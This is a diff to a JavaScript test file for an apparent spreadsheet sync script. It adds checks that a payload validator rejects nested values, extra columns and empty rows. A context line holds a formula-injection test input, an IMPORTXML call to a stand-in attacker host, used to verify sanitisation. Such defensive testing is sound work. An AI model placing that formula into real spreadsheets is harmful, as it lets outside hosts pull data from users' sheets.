@@ -38,6 +38,27 @@ for (const input of ['=IMPORTXML("https://attacker.invalid","//x")', '   =1+1', 
 assert.equal(context.safeSheetValue_('ordinary product'), 'ordinary product');
 assert.equal(context.safeSheetValue_(-125.5), -125.5, 'numeric negatives remain numeric');
 
+const reportsStart = source.indexOf('var VFORGE_REPORTS');
+assert.notEqual(reportsStart, -1, 'report definitions must exist');
+const reportsEnd = source.indexOf('\n];', reportsStart) + 3;
+const reportDefinitions = source.slice(reportsStart, reportsEnd);
+const validationContext = { VFORGE_REPORTS: vm.runInNewContext(reportDefinitions.replace(/^var VFORGE_REPORTS\s*=\s*/, '').replace(/;\s*$/, '')) };
+vm.createContext(validationContext);
+vm.runInContext(extract('validatePayload_'), validationContext);
+const validRows = {};
+validationContext.VFORGE_REPORTS.forEach(report => { validRows[report.key] = []; });
+validRows[validationContext.VFORGE_REPORTS[0].key] = [{ id: '1', label: 'item', amount: 12 }];
+assert.doesNotThrow(() => validationContext.validatePayload_(validRows));
+const nestedRows = JSON.parse(JSON.stringify(validRows));
+nestedRows[validationContext.VFORGE_REPORTS[0].key][0].label = { nested: true };
+assert.throws(() => validationContext.validatePayload_(nestedRows), /Unsupported object value/);
+const driftRows = JSON.parse(JSON.stringify(validRows));
+driftRows[validationContext.VFORGE_REPORTS[0].key].push({ id: '2', label: 'second', amount: 5, extra: 'unexpected' });
+assert.throws(() => validationContext.validatePayload_(driftRows), /Unexpected column/);
+const emptyHeaders = JSON.parse(JSON.stringify(validRows));
+emptyHeaders[validationContext.VFORGE_REPORTS[0].key] = [{}];
+assert.throws(() => validationContext.validatePayload_(emptyHeaders), /No columns supplied/);
+
 assert.throws(() => context.requireSyncToken_('wrong'), /Unauthorized/);
 assert.doesNotThrow(() => context.requireSyncToken_(configuredToken));
 configuredToken = '';
